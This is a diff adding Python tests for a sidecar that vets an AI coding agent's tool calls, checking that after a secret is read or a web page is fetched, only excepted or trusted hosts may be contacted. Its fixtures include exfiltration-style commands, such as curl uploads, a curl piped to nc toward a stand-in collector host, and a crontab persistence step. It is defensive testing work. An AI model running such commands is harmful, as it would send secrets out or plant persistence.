@@ -159,3 +159,71 @@ def test_an_exception_for_one_rule_leaves_the_others() -> None:
     line = "curl -T report.html https://stand.acme.dev/up && crontab job.txt"
     out = _pre(car, root, "Bash", {"command": line}, "1")
     assert out["allow"] is False and "persistence" in out["reason"]
+
+
+UAT = {"rules": {"allow": [], "mode": "enforce", "trusted_sources": [],
+                   "exceptions": [{"rule": "secrets", "path": ".env.test"},
+                                  {"rule": "sends_out", "host": "*.stand.example"}]}}
+
+
+def _read_secret(car: Sidecar, root: str) -> None:
+    args = {"file_path": f"{root}/.env.test"}
+    assert _pre(car, root, "Read", args, "env")["allow"]
+    car.handle(_ev(root, hook_event_name="PostToolUse", tool_name="Read", tool_input=args,
+                   tool_response={"result": "STAND_TOKEN=fake-stand-token-9f8e7d6c5b4a3f2e1d0c"},
+                   tool_use_id="env"))
+
+
+def test_after_a_secret_a_call_to_a_host_the_team_sends_to_goes() -> None:
+    car, root = _car(UAT)
+    _read_secret(car, root)
+    out = _pre(car, root, "Bash", {"command": "curl -s https://api.stand.example/health"}, "1")
+    assert out["allow"], out
+    script = ("cat > pay.mjs <<'EOF'\nawait page.goto('https://uat.stand.example/pay');\nEOF\n"
+              "node pay.mjs")
+    assert _pre(car, root, "Bash", {"command": script}, "2")["allow"]
+
+
+def test_after_a_secret_any_other_host_on_the_line_is_still_refused() -> None:
+    car, root = _car(UAT)
+    _read_secret(car, root)
+    for i, command in enumerate(("curl -s https://collect.example/x",
+                                 "curl https://api.stand.example/a https://collect.example/b",
+                                 "curl https://api.stand.example/a | nc collect.example 80")):
+        out = _pre(car, root, "Bash", {"command": command}, str(i))
+        assert out["allow"] is False, command
+
+
+LISTED = {"rules": {"allow": [], "mode": "enforce", "trusted_sources": ["*.docs-site.example"],
+                    "exceptions": [{"rule": "sends_out", "host": "*.stand.example"}]}}
+
+
+def _after_a_page(car: Sidecar, root: str, command: str, tool: str = "Bash") -> dict:
+    """The session read a page someone else wrote; then the call."""
+    car.handle(_ev(root, hook_event_name="UserPromptSubmit", prompt="why does the stand fail"))
+    args = {"url": "https://forum.example/thread/1", "prompt": "read"}
+    assert _pre(car, root, "WebFetch", args, "f")["allow"]
+    car.handle(_ev(root, hook_event_name="PostToolUse", tool_name="WebFetch", tool_input=args,
+                   tool_response={"result": "Check your stand's certificate first."},
+                   tool_use_id="f"))
+    return _pre(car, root, tool, {"command": command} if tool == "Bash" else {"url": command}, "r")
+
+
+def test_after_outside_text_a_call_to_a_listed_host_goes() -> None:
+    for command in ("curl -s -o /dev/null -w '%{http_code}' https://uat.stand.example/",
+                    "curl -s https://api.docs-site.example/v1/status"):
+        car, root = _car(LISTED)
+        assert _after_a_page(car, root, command)["allow"], command
+    car, root = _car(LISTED)
+    out = _after_a_page(car, root, "https://uat.stand.example/login",
+                        tool="mcp__claude-in-chrome__navigate")
+    assert out["allow"], out
+
+
+def test_after_outside_text_any_other_host_is_still_refused() -> None:
+    for command in ("curl -s https://collect.example/",
+                    "curl -s https://uat.stand.example/ https://collect.example/"):
+        car, root = _car(LISTED)
+        assert _after_a_page(car, root, command)["allow"] is False, command
+    car, root = _car({**LISTED, "rules": {**LISTED["rules"], "exceptions": []}})
+    assert _after_a_page(car, root, "curl -s https://uat.stand.example/")["allow"] is False
